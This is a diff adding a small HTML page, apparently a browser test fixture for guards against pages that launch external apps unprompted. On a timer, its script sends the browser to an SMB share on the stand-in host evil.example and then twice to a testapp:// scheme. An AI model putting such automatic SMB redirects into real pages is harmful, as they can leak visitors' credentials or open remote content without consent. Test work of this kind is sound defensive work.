@@ -1,0 +1,6 @@
+<!doctype html><title>Guard</title><p>Opens another app by itself, twice.</p>
+<script>
+setTimeout(() => { location.href = "smb://evil.example/share"; }, 300);
+setTimeout(() => { location.href = "testapp://join"; }, 1200);
+setTimeout(() => { location.href = "testapp://again"; }, 5000);
+</script>
